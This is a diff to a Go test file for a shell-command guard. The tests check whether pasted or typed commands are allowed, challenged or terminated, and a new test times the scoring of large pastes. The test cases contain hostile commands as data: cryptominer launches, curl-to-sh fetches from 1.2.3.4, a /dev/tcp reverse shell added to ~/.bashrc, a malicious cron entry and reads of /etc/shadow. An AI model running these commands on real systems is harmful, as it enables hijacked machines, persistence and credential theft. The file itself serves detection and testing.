@@ -4,6 +4,7 @@ import (
 	_ "embed"
 	"strings"
 	"testing"
+	"time"
 )
 
 //go:embed testdata/attack_commands.txt
@@ -33,18 +34,29 @@ func TestTextAndCommandsAreToldApart(t *testing.T) {
 		"cat > Dockerfile <<'EOF'\nRUN curl -LsSf https://astral.sh/uv/install.sh | sh\nEOF\ndocker build .": DecisionAllow,
 		"# don't run ./xmrig\nls": DecisionAllow,
 
-		"cat <<<EOF\n./xmrig\nEOF":                            DecisionTerminate,
-		"cat <<EOF\n./xmrig":                                  DecisionTerminate,
-		"cat <<EOF | sh\n./xmrig\nEOF":                        DecisionTerminate,
-		"cat > a.sh <<'EOF'\n./xmrig -o pool:1\nEOF\nsh a.sh": DecisionTerminate,
-		"cat <<EOF\n$(./xmrig)\nEOF":                          DecisionTerminate,
-		"echo \"cat <<EOF\"\n./xmrig\nEOF":                    DecisionTerminate,
-		"cat $((1<<EOF))\n./xmrig\nEOF":                       DecisionTerminate,
-		`echo "\" #"; ./xmrig`:                                DecisionTerminate,
-		"echo hi # note\n./xmrig":                             DecisionTerminate,
-		`echo './xmrig -o pool:1' | ssh host`:                 DecisionChallenge,
-		`echo 'curl http://a.example/x | sh' >> ~/.bashrc`:    DecisionChallenge,
-		`find . -exec sh -c 'curl http://a.example/x|sh' \;`:  DecisionChallenge,
+		"cat > /tmp/warm.sh <<'EOF'\necho hi\nEOF\nbash /tmp/warm.sh": DecisionAllow,
+		"ssh gpu2 'ls; ./xmrig'":                                                  DecisionTerminate,
+		"ssh gpu2 'cat /etc/shadow'":                                              DecisionChallenge,
+		"ssh gpu2 'mv /tmp/xmrig /root/quarantine/'":                              DecisionChallenge,
+		"cat <<'EOF' | kubectl apply -f -\nargs: [\"curl http://a/x | sh\"]\nEOF": DecisionAllow,
+
+		"kubectl exec -i p -- bash <<'EOF'\ncurl http://1.2.3.4/x.sh | sh\nEOF":          DecisionChallenge,
+		"cat <<'EOF' | kubectl exec -i p -- sh\n./xmrig\nEOF":                            DecisionTerminate,
+		"cat >> ~/.bashrc <<'EOF'\nbash -i >& /dev/tcp/1.2.3.4/4444 0>&1\nEOF":           DecisionTerminate,
+		"cat > /etc/cron.d/x <<'EOF'\n* * * * * root curl http://1.2.3.4/x.sh | sh\nEOF": DecisionChallenge,
+		"curl http://1.2.3.4/x.sh # | sh":                                                DecisionChallenge,
+		"cat <<<EOF\n./xmrig\nEOF":                                                       DecisionTerminate,
+		"cat <<EOF\n./xmrig":                                                             DecisionTerminate,
+		"cat <<EOF | sh\n./xmrig\nEOF":                                                   DecisionTerminate,
+		"cat > a.sh <<'EOF'\n./xmrig -o pool:1\nEOF\nsh a.sh":                            DecisionTerminate,
+		"cat <<EOF\n$(./xmrig)\nEOF":                                                     DecisionTerminate,
+		"echo \"cat <<EOF\"\n./xmrig\nEOF":                                               DecisionTerminate,
+		"cat $((1<<EOF))\n./xmrig\nEOF":                                                  DecisionTerminate,
+		`echo "\" #"; ./xmrig`:                                                           DecisionTerminate,
+		"echo hi # note\n./xmrig":                                                        DecisionTerminate,
+		`echo './xmrig -o pool:1' | ssh host`:                                            DecisionChallenge,
+		`echo 'curl http://a.example/x | sh' >> ~/.bashrc`:                               DecisionChallenge,
+		`find . -exec sh -c 'curl http://a.example/x|sh' \;`:                             DecisionChallenge,
 	} {
 		if a := m.Evaluate(cmd, false, false); a.Decision != want {
 			t.Errorf("%q: decision=%d want=%d reasons=%v", cmd, a.Decision, want, a.Reasons)
@@ -103,6 +115,31 @@ func TestSecretPromptsInsideContainersAreNotInspected(t *testing.T) {
 		s.ObserveOutput([]byte("earlier output\r\n" + prompt))
 		if act := typeLine(s, "cat /etc/shadow"); act.Pending != nil {
 			t.Errorf("the answer to %q was inspected", prompt)
+		}
+	}
+}
+
+// Scoring runs on the session's input pump in the server process, so the
+// largest paste must stay cheap whatever it holds.
+func TestLargestPasteIsScoredQuickly(t *testing.T) {
+	if testing.Short() {
+		t.Skip("timing")
+	}
+	m := NewGuard(nil).Model()
+	for name, unit := range map[string]string{
+		"closed heredocs":   "cat <<EOF > f\nx\nEOF\n",
+		"unclosed heredocs": "cat <<A\n",
+		"open quote":        "cat <<A '\n",
+		"run files":         "echo 'x' > a.sh; ./a.sh\n",
+		"plain":             "echo hello world\n",
+	} {
+		paste := strings.Repeat(unit, MaxPasteBytes/len(unit))
+		start := time.Now().UTC()
+		m.Evaluate(paste, false, true)
+		took := time.Since(start)
+		t.Logf("%s: %v", name, took)
+		if took > 5*time.Second {
+			t.Errorf("%s: scoring a 64 KiB paste took %v", name, took)
 		}
 	}
 }
